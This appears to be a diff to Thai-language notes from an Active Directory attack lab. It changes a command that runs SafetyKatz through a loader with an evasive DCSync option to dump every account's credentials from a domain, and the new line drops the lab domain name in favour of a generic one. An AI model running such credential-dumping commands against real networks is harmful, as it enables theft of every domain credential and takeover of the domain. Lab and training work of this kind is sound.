@@ -30,7 +30,7 @@ C:\AD\Tools\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args "lsadump::evasive-
 
 **เอาแม่งหมดทุกคน**
 ```powershell
-C:\AD\Tools\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args "lsadump::evasive-dcsync /domain:dollarcorp.moneycorp.local /all /csv" "exit"
+.\Loader.exe -path .\SafetyKatz.exe -args "lsadump::evasive-dcsync /domain:tech.corp /all /csv" "exit"
 ```
 
 ---
